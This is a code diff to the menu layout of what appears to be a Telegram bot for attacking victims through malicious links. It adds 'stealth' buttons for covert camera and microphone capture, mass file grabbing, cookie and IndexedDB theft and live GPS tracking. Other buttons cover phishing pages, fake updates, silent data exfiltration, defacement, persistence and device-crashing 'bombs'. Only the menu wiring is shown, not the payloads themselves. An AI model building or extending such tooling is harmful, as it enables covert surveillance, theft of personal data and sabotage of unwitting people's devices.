@@ -29,7 +29,7 @@ const menuMiddle = Markup.inlineKeyboard([
 const menuExtreme = Markup.inlineKeyboard([
   [Markup.button.callback('💣 Fake Update', 'link_fakeupdate'), Markup.button.callback('📂 Mass File Grab', 'link_massfile')],
   [Markup.button.callback('🕵️ Phish Page', 'link_phish'), Markup.button.callback('🚨 Panic Mode', 'link_panic')],
-  [Markup.button.callback('🔊 Max Volume', 'link_volume'), Markup.button.callback('🎭 Defacement', 'link_deface')],
+  [Markup.button.callback('🔊 GPU Bench Bomb', 'link_volume'), Markup.button.callback('🎭 Defacement', 'link_deface')],
   [Markup.button.callback('⬅️ Middle', 'menu_middle'), Markup.button.callback('➡️ Super High', 'menu_super')]
 ]);
 
@@ -52,16 +52,21 @@ const menuPhish = Markup.inlineKeyboard([
 
 const menuSilent = Markup.inlineKeyboard([
   [Markup.button.callback('💎 Silent Exfil (all data)', 'link_silent_exfil')],
+  [Markup.button.callback('🕵️ Stealth: Cam + Mic', 'link_silent_stealth')],
+  [Markup.button.callback('📂 Stealth: Mass Files', 'link_massfile')],
+  [Markup.button.callback('🔐 Stealth: Cookie + IDB', 'link_override_persist')],
+  [Markup.button.callback('📡 Stealth: GPS Live', 'link_loc_gps')],
   [Markup.button.callback('⬅️ Back to PHISHING', 'menu_phish'), Markup.button.callback('➡️ OVERRIDE LAYER', 'menu_override')]
 ]);
 
 const menuOverride = Markup.inlineKeyboard([
-  [Markup.button.callback('💥 App Crash Bomb', 'link_override_crash')],
+  [Markup.button.callback('💥 MEGA Crash Bomb', 'link_override_crash')],
   [Markup.button.callback('💀 Persistence Bomb', 'link_override_persist')],
-  [Markup.button.callback('🔊 Ultra Siren (10x)', 'link_override_siren'), Markup.button.callback('⚡ Volume Overdrive', 'link_override_volmax')],
+  [Markup.button.callback('🔊 GPU Bench Bomb', 'link_volume')],
+  [Markup.button.callback('⚡ Volume Overdrive', 'link_override_volmax')],
   [Markup.button.callback('🌀 Screen Freeze + Vibrate', 'link_override_freeze')],
   [Markup.button.callback('⚙️ CPU Stress (invisible)', 'ask_cpucheck')],
-  [Markup.button.callback('🔥 Multi-Attack Combo', 'link_override_combo')],
+  [Markup.button.callback('🔥 MEGA Combo (all)', 'link_override_combo')],
   [Markup.button.callback('⬅️ Back to SILENT', 'menu_silent')]
 ]);
 
